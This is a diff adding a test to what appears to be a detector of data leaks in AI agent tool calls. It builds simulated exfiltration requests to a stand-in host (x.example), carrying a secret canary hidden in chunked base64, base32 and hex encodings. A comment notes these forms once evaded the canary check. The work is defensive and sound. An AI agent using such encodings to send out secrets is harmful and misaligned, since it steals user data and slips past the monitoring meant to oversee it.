@@ -2650,3 +2650,76 @@ def test_chunked_and_separated_encodings_do_not_downgrade():
         result = replay_actions([http(payload)])
         assert result["verdict"] != "malicious", payload
         assert "canary-in-egress-payload" not in result["flags"]
+
+
+def test_punctuation_chunked_encodings_do_not_downgrade():
+    # Mirror of the txguard punctuation round: dot/colon/comma/
+    # semicolon/pipe chunk separators split into equal-length
+    # tokens and already joined, but slash is in the standard
+    # base64 alphabet and dash/underscore are in the URL-safe
+    # one, so chunks joined by those read as one token that
+    # decodes to nothing; base32 chunks joined by any of the
+    # three, hex pairs joined by dot/comma/semicolon/pipe/
+    # underscore/slash, and xxd groups joined by any
+    # punctuation likewise passed contains_canary whole
+    # (reproduced). Hostnames, paths, MAC addresses, dates,
+    # and benign fingerprints stay clean: a match still
+    # requires the full canary.
+    import base64
+    import json
+    from skillcensus.agentloop import replay_actions
+    from skillcensus.detonate import contains_canary
+
+    raw = CANARY.encode()
+    blob = base64.b64encode(
+        b"prefix-data-" + raw + b"-suffix").decode()
+    blob32 = base64.b32encode(
+        b"prefix-data-" + raw + b"-suffix").decode()
+
+    def chunk(token, width, sep):
+        return sep.join(token[i:i + width]
+                        for i in range(0, len(token), width))
+
+    pairs = [f"{byte:02x}" for byte in raw]
+    groups = [raw[i:i + 2].hex() for i in range(0, len(raw), 2)]
+    forms = (
+        [chunk(blob, 8, sep) for sep in ".:,;|-_/"]
+        + [chunk(blob32, 8, sep) for sep in ".:,;|-_/"]
+        + [chunk(blob32.lower(), 8, sep) for sep in "-_/"]
+        + [sep.join(pairs) for sep in ".:,;|-_/"]
+        + [sep.join(groups) for sep in ".:,;|-_/"]
+    )
+
+    def http(body):
+        return {"tool": "http_request",
+                "arguments": {"url": "https://x.example",
+                              "body": body}}
+
+    for payload in forms:
+        assert contains_canary(f"leaked {payload} done"), payload
+        assert payload not in redact_output(f"leaked {payload} done")
+        result = replay_actions([http(payload)])
+        assert result["verdict"] == "malicious", payload
+        assert "canary-in-egress-payload" in result["flags"]
+        assert payload not in json.dumps(result)
+    benign = [
+        "aa:bb:cc:dd:ee:ff",
+        "192.168.001.001",
+        "dead.beef.cafe.f00d.1234.5678",
+        "path/to/some/file/name/here/ok",
+        "2026-12-19 04:05:44 PST",
+        chunk(base64.b64encode(
+            b"hello world this is a benign payload for "
+            b"wrapping tests ok").decode(), 8, "/"),
+        chunk(base64.b32encode(
+            b"hello world this is a benign payload ok"
+        ).decode(), 8, "-"),
+        ".".join(f"{i:02x}" for i in range(20)),
+        "_".join(f"{i:02x}" for i in range(20)),
+        "-".join(f"{i:04x}" for i in range(8)),
+    ]
+    for payload in benign:
+        assert not contains_canary(payload), payload
+        result = replay_actions([http(payload)])
+        assert result["verdict"] != "malicious", payload
+        assert "canary-in-egress-payload" not in result["flags"]
